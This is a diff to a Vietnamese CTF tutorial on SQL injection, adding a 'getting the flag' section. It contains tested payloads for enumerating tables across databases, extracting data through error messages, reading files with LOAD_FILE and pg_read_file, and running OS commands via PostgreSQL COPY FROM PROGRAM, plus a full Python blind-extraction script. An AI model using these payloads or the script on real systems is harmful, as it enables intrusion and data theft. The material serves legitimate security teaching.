@@ -6,7 +6,7 @@ SQL injection xảy ra khi dữ liệu bạn gửi lên được **ghép thẳng
 
 ![Cơ chế SQL injection](hinh-anh/co-che-sqli.svg)
 
-> **Môi trường đã chạy thử:** MariaDB 10.11 (tương thích MySQL), PostgreSQL 16, SQLite 3.46, bằng một bộ kiểm thử tự động khoảng 130 payload đặt trong các câu truy vấn mẫu. Payload cho MSSQL và Oracle được đối chiếu từ PayloadsAllTheThings và SQL injection cheat sheet của PortSwigger, chưa chạy thử.
+> **Môi trường đã chạy thử:** MariaDB 10.11 (tương thích MySQL), PostgreSQL 16, SQLite 3.46, bằng một bộ kiểm thử tự động khoảng 130 payload đặt trong các câu truy vấn mẫu. Mục [Lấy flag](#lấy-flag) chạy thêm trên một trang tìm sản phẩm thật nối với cả ba hệ, flag cất ở database khác, schema khác và trong tệp. Payload cho MSSQL và Oracle được đối chiếu từ PayloadsAllTheThings và SQL injection cheat sheet của PortSwigger, chưa chạy thử.
 
 ## Mục lục
 
@@ -209,9 +209,11 @@ Khi trang in thông báo lỗi của cơ sở dữ liệu nhưng không in kết
 | PostgreSQL | `x' AND 1=CAST((SELECT flag FROM flags) AS int)-- -` | `invalid input syntax for type integer: "FLAG{...}"` |
 | MSSQL | `x' AND 1=CONVERT(int,(SELECT TOP 1 flag FROM flags))-- -` | `Conversion failed when converting the varchar value 'FLAG{...}'` |
 | Oracle | `x' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT flag FROM flags WHERE ROWNUM=1))-- -` | `DRG-11701: thesaurus FLAG{...} does not exist` |
-| SQLite | Không có cách in dữ liệu qua lỗi | Dùng lỗi có điều kiện (mục dưới) |
+| SQLite | `Ao thun' AND json_extract('{}',(SELECT flag FROM flags))-- -` | `bad JSON path: 'FLAG{...}'` |
 
 `extractvalue` và `updatexml` chỉ in được khoảng 30 ký tự (MariaDB in khoảng 30, MySQL in 32). Dữ liệu dài thì lấy từng đoạn: `SUBSTRING((SELECT flag FROM flags),1,30)`, rồi `SUBSTRING(...,31,30)`.
+
+Dòng SQLite lợi dụng việc `json_extract` in nguyên đường dẫn JSON sai vào thông báo lỗi, mà đường dẫn ở đây chính là flag. Các hàm JSON có sẵn trong SQLite từ bản 3.38, đã thử với 3.46. Để ý chữ `Ao thun` ở đầu: với `x'`, không sản phẩm nào khớp nên SQLite khỏi tính vế sau, và lỗi không bao giờ xảy ra (đã thử). Không biết giá trị nào có thật thì đặt vào UNION: `x' UNION SELECT json_extract('{}',(SELECT group_concat(flag) FROM flags)),NULL-- -`.
 
 ## Blind kiểu đúng/sai
 
@@ -385,9 +387,193 @@ Hai mẹo nữa ngoài cú pháp SQL:
 
 ## Lấy flag
 
-- Liệt kê **tất cả** các bảng, kể cả ở cơ sở dữ liệu hoặc schema khác. Flag hay nằm ở bảng tên `flag`, `flags`, `secret`, hoặc trong mật khẩu của admin.
-- Nếu flag không nằm trong cơ sở dữ liệu, thử đọc tệp: `LOAD_FILE('/flag.txt')` (MySQL), `pg_read_file('/flag.txt')` (PostgreSQL).
-- Lấy được mật khẩu admin dạng rõ thì đăng nhập. Dạng băm thì thử bẻ offline hoặc dùng UNION để vượt đăng nhập như mục trên.
+Liệt kê được bảng `users` rồi dừng lại là lỗi kinh điển: flag thường không nằm ở đó. Mục này đi trọn đường từ "có injection" tới "có flag".
+
+Mọi payload đã chạy trên một trang tìm sản phẩm với câu truy vấn `SELECT name, price FROM products WHERE name = '<dữ liệu của bạn>'` (hai cột), lần lượt nối với MariaDB 10.11, PostgreSQL 16 và SQLite 3.46. Flag được cất ở **database khác** (MariaDB), **schema khác** (PostgreSQL), một bảng riêng (SQLite), và trong tệp `/flag.txt` của máy chạy cơ sở dữ liệu.
+
+### Bước 1: liệt kê mọi bảng, kể cả ngoài database hiện tại
+
+Điều kiện `table_schema=database()` chỉ cho bạn thấy database của ứng dụng. Hãy liệt kê mọi thứ nằm ngoài phần hệ thống, cả bảng lẫn cột trong một lần:
+
+**MySQL, MariaDB:**
+
+```text
+x' UNION SELECT GROUP_CONCAT(table_schema,'.',table_name,'.',column_name SEPARATOR ' | '),2 FROM information_schema.columns WHERE table_schema NOT IN ('mysql','information_schema','performance_schema','sys')-- -
+```
+
+Kết quả thử: `secret.flag_9f2c.gia_tri | shop.products.name | shop.products.price | shop.users.id | ...`. Bảng flag nằm ở database `secret`, còn ứng dụng dùng database `shop`.
+
+**PostgreSQL:**
+
+```text
+x' UNION SELECT string_agg(table_schema||'.'||table_name||'.'||column_name, ' | '),NULL FROM information_schema.columns WHERE table_schema NOT IN ('pg_catalog','information_schema')-- -
+```
+
+Kết quả thử: `public.products.price | bi_mat.flags.id | ... | bi_mat.flags.flag`. Flag nằm ở schema `bi_mat`, không phải `public`.
+
+**SQLite** (không có schema, cột `sql` của `sqlite_master` chứa luôn câu tạo bảng):
+
+```text
+x' UNION SELECT group_concat(sql,' | '),NULL FROM sqlite_master-- -
+```
+
+Kết quả thử: `CREATE TABLE products(...) | CREATE TABLE users(...) | CREATE TABLE flags(id INTEGER, flag TEXT)`.
+
+Cơ sở dữ liệu lớn quá, muốn tìm thẳng theo tên (MySQL):
+
+```text
+x' UNION SELECT GROUP_CONCAT(table_schema,'.',table_name,'.',column_name),2 FROM information_schema.columns WHERE column_name LIKE '%flag%' OR table_name LIKE '%flag%'-- -
+```
+
+Kết quả lẫn vài cột hệ thống tên `FLAG`, `FLAGS` trong `information_schema` và `performance_schema` (vì `LIKE` không phân biệt hoa thường), cứ bỏ qua chúng.
+
+### Bước 2: đọc bảng chứa flag
+
+Bảng ở database hay schema khác thì ghi tên đầy đủ, có dấu chấm ở giữa:
+
+```text
+x' UNION SELECT GROUP_CONCAT(gia_tri),2 FROM secret.flag_9f2c-- -          MySQL: database.bảng
+x' UNION SELECT string_agg(flag,','),NULL FROM bi_mat.flags-- -            PostgreSQL: schema.bảng
+x' UNION SELECT group_concat(flag),NULL FROM flags-- -                     SQLite
+```
+
+**PostgreSQL có lối tắt không cần biết tên cột.** `query_to_xml` chạy một câu truy vấn bất kỳ rồi trả về kết quả dạng XML, gói gọn trong một giá trị:
+
+```text
+x' UNION SELECT query_to_xml('select * from bi_mat.flags',true,true,'')::text,NULL-- -
+x' UNION SELECT schema_to_xml('bi_mat',true,true,'')::text,NULL-- -
+```
+
+Dòng đầu đổ cả một bảng, dòng sau đổ cả một schema. Còn `database_to_xml(true,true,'')` đổ toàn bộ cơ sở dữ liệu: trên lab chỉ ra 427 ký tự, nhưng cơ sở dữ liệu thật có thể nặng hàng MB, nên chỉ dùng khi biết nó nhỏ.
+
+### Khi trang chỉ in thông báo lỗi
+
+| Hệ quản trị | Payload | Kết quả thử |
+|---|---|---|
+| MariaDB | `x' AND extractvalue(1,concat(0x7e,(SELECT SUBSTRING(gia_tri,1,30) FROM secret.flag_9f2c)))-- -` | `XPATH syntax error: '~FLAG{p2h_mysql_db_khac_rat_dai'`. Đổi `1,30` thành `31,30` để lấy đoạn sau, đoạn trả về chỉ còn `~` là đã hết |
+| PostgreSQL | `x' AND 1=CAST((SELECT string_agg(flag,',') FROM bi_mat.flags) AS int)-- -` | `invalid input syntax for type integer: "FLAG{...}"` |
+| PostgreSQL, cả bảng trong một lỗi | `x' AND 1=CAST((SELECT query_to_xml('select * from bi_mat.flags',true,true,'')::text) AS int)-- -` | Nguyên bảng dạng XML nằm trong thông báo lỗi |
+| SQLite | `Ao thun' AND json_extract('{}',(SELECT flag FROM flags))-- -` | `bad JSON path: 'FLAG{...}'` |
+
+Không lấy đoạn thì flag 58 ký tự trên lab chỉ hiện `~FLAG{p2h_mysql_db_khac_rat_d...`, vì MariaDB cắt thông báo lỗi này còn 32 ký tự. Rất dễ tưởng nhầm đó là flag.
+
+Ở dòng PostgreSQL thứ hai, cặp `(SELECT ...)` bọc quanh `query_to_xml` là bắt buộc. Thiếu nó, trang không báo lỗi gì khi dùng `x'` (đã thử): PostgreSQL chỉ gọi hàm khi có dòng khớp điều kiện, mà không sản phẩm nào tên `x`. Bọc trong `(SELECT ...)` thì phần đó được tính một lần trước khi quét bảng. SQLite cũng chỉ tính vế sau `AND` khi có dòng khớp, nhưng bọc thêm `(SELECT ...)` vẫn không báo lỗi (đã thử), nên dòng SQLite dùng `Ao thun`, một tên sản phẩm có thật.
+
+### Khi trang không in gì: đọc tệp và chạy lệnh
+
+| Hệ quản trị | Payload | Kết quả thử |
+|---|---|---|
+| MariaDB | `x' UNION SELECT LOAD_FILE('/flag.txt'),2-- -` | Ra flag, nhưng là tệp của **máy chạy cơ sở dữ liệu** (xem bên dưới) |
+| PostgreSQL | `x' UNION SELECT pg_read_file('/flag.txt'),NULL-- -` | Ra flag. Cần quyền superuser, kiểm tra bằng `SELECT rolsuper FROM pg_roles WHERE rolname=current_user` |
+
+**`LOAD_FILE` và `pg_read_file` đọc tệp trên máy cơ sở dữ liệu, không phải máy web.** Trong Docker, hai thứ này thường là hai container khác nhau. Khi thử, `LOAD_FILE('/flag.txt')` trả về flag cất trong container MariaDB, khác hẳn flag cất trong container web. Đề bài nói flag ở "server" mà đọc ra thứ lạ, hãy nhớ điều này.
+
+PostgreSQL cho chạy lệnh hệ điều hành bằng `COPY ... FROM PROGRAM`, cần stacked queries (psycopg2 cho phép) và quyền superuser. Ba request lần lượt: tạo bảng chứa kết quả, đọc bảng, rồi dọn dẹp:
+
+```text
+x'; CREATE TABLE p2h_kq(t text); COPY p2h_kq FROM PROGRAM 'cat /flag.txt; id';-- -
+x' UNION SELECT string_agg(t,' | '),NULL FROM p2h_kq-- -
+x'; DROP TABLE p2h_kq;-- -
+```
+
+Kết quả thử: `FLAG{p2h_pg_tep} | uid=70(postgres) gid=70(postgres) groups=70(postgres)`. Lệnh chạy trên máy cơ sở dữ liệu bằng user `postgres`. Đừng tìm cách nhét `COPY` vào `query_to_xml` để khỏi cần stacked queries: PostgreSQL từ chối với lỗi `COPY is not allowed in a non-volatile function` (đã thử).
+
+### Khi chỉ có đúng/sai hoặc thời gian: script dò trọn gói
+
+Script dưới đây làm đủ ba bước theo kiểu hỏi đáp: liệt kê bảng (ngoài phần hệ thống), bạn chọn bảng, liệt kê cột, bạn chọn cột, rồi đọc dữ liệu. Mỗi ký tự tốn khoảng 7 request nhờ tìm kiếm nhị phân.
+
+```python
+import sys
+import time
+import requests
+
+URL = sys.argv[1] if len(sys.argv) > 1 else "http://target/search"
+HE = sys.argv[2] if len(sys.argv) > 2 else "mysql"          # mysql, pg hoặc sqlite
+CHE_DO = sys.argv[3] if len(sys.argv) > 3 else "dung-sai"   # hoặc thoi-gian (mysql, pg)
+s = requests.Session()
+
+CHO = {                                     # bắt cơ sở dữ liệu chờ 1 giây khi điều kiện đúng
+    "mysql": "(SELECT 1 FROM (SELECT IF(({d}),SLEEP(1),0))a)",
+    "pg": "(SELECT CASE WHEN ({d}) THEN pg_sleep(1) ELSE pg_sleep(0) END) IS NOT NULL",
+}
+
+
+def dung(dieu_kien):
+    """Gửi một request, trả về True nếu điều kiện SQL đúng."""
+    if CHE_DO == "thoi-gian":
+        bat_dau = time.time()
+        s.get(URL, params={"q": "Ao thun' AND " + CHO[HE].format(d=dieu_kien) + "-- -"}, timeout=15)
+        return time.time() - bat_dau > 0.9
+    r = s.get(URL, params={"q": f"Ao thun' AND ({dieu_kien})-- -"}, timeout=10)
+    time.sleep(0.2)                             # giữ nhịp vừa phải
+    return "Con hang" in r.text                 # chữ chỉ hiện khi điều kiện đúng, sửa theo bài
+
+
+DO = {
+    "mysql": {
+        "bang": "SELECT GROUP_CONCAT(table_schema,'.',table_name) FROM information_schema.tables"
+                " WHERE table_schema NOT IN ('mysql','information_schema','performance_schema','sys')",
+        "cot": "SELECT GROUP_CONCAT(column_name) FROM information_schema.columns"
+               " WHERE CONCAT(table_schema,'.',table_name)='{bang}'",
+        "du_lieu": "SELECT GROUP_CONCAT({cot}) FROM {bang}",
+        "ky_tu": "ASCII(SUBSTRING(({q}),{i},1))",
+    },
+    "pg": {
+        "bang": "SELECT string_agg(table_schema||'.'||table_name,',') FROM information_schema.tables"
+                " WHERE table_schema NOT IN ('pg_catalog','information_schema')",
+        "cot": "SELECT string_agg(column_name,',') FROM information_schema.columns"
+               " WHERE table_schema||'.'||table_name='{bang}'",
+        "du_lieu": "SELECT string_agg({cot}::text,',') FROM {bang}",
+        "ky_tu": "ASCII(SUBSTRING(({q}),{i},1))",
+    },
+    "sqlite": {
+        "bang": "SELECT group_concat(name) FROM sqlite_master WHERE type='table'",
+        "cot": "SELECT group_concat(name) FROM pragma_table_info('{bang}')",
+        "du_lieu": "SELECT group_concat({cot}) FROM {bang}",
+        "ky_tu": "unicode(substr(({q}),{i},1))",
+    },
+}[HE]
+
+
+def lay(truy_van, toi_da=300):
+    """Đọc từng ký tự kết quả của một câu SELECT bằng tìm kiếm nhị phân."""
+    ket_qua = ""
+    for i in range(1, toi_da + 1):
+        thap, cao = 0, 127
+        while thap < cao:
+            giua = (thap + cao) // 2
+            if dung(f"{DO['ky_tu'].format(q=truy_van, i=i)}>{giua}"):
+                thap = giua + 1
+            else:
+                cao = giua
+        if thap == 0:                           # hết chuỗi
+            break
+        ket_qua += chr(thap)
+        print("\r" + ket_qua, end="", flush=True)
+    print()
+    return ket_qua
+
+
+print("Các bảng:", lay(DO["bang"]))
+bang = input("Chọn bảng: ").strip()
+print("Các cột:", lay(DO["cot"].format(bang=bang)))
+cot = input("Chọn cột: ").strip()
+print("Dữ liệu:", lay(DO["du_lieu"].format(bang=bang, cot=cot)))
+```
+
+Chạy: `python sqli_do.py http://target/search mysql dung-sai`. Trước khi chạy, sửa cho đúng bài: tên tham số `q`, giá trị có thật `Ao thun` (dùng giá trị có thật để vế `AND` luôn được tính), và dòng chữ chỉ hiện khi điều kiện đúng.
+
+Kết quả thử ở chế độ `dung-sai`: cả ba hệ đều ra flag. Với MariaDB, script tự tìm ra database `secret` mà trang web không hề nhắc tới, rồi đọc trọn flag 58 ký tự.
+
+Chế độ `thoi-gian` dành cho trang không đổi gì cả: mỗi điều kiện đúng làm trang chậm 1 giây. Trọn ba bước mất 7 phút 37 giây với MariaDB (bảng `secret.flag_9f2c,shop.products,shop.users`, cột `gia_tri`, rồi flag 58 ký tự) và 5 phút 5 giây với PostgreSQL. Chậm, nhưng chạy một lần là xong. SQLite không có hàm `sleep` nên script không có chế độ thời gian cho nó.
+
+Trang chậm sẵn hoặc mạng chập chờn thì đổi `SLEEP(1)`, `pg_sleep(1)` thành 2 giây và ngưỡng `0.9` thành `1.9`, để một request chậm tình cờ không bị hiểu nhầm là "đúng".
+
+### Flag không nằm trong cơ sở dữ liệu
+
+- **Flag ở trang chỉ admin xem được:** lấy mật khẩu admin rồi đăng nhập. Mật khẩu dạng băm thì bẻ offline, hoặc dùng UNION để [vượt trang đăng nhập](#vượt-trang-đăng-nhập) bằng một mật khẩu băm do bạn chọn.
+- **Flag nằm trong tệp của máy web:** SQL injection không với tới được. Tìm lỗ hổng khác trên trang (đọc tệp, chạy lệnh), hoặc ghi webshell nếu cơ sở dữ liệu và web chạy chung máy, xem [Đọc, ghi tệp và chạy lệnh](#đọc-ghi-tệp-và-chạy-lệnh).
+- Xem thêm cách dò theo từng tình huống ở [Tìm và lấy flag](../00-Phuong-Phap/09-Tim-Va-Lay-Flag.md).
 
 ## Luyện tập
 
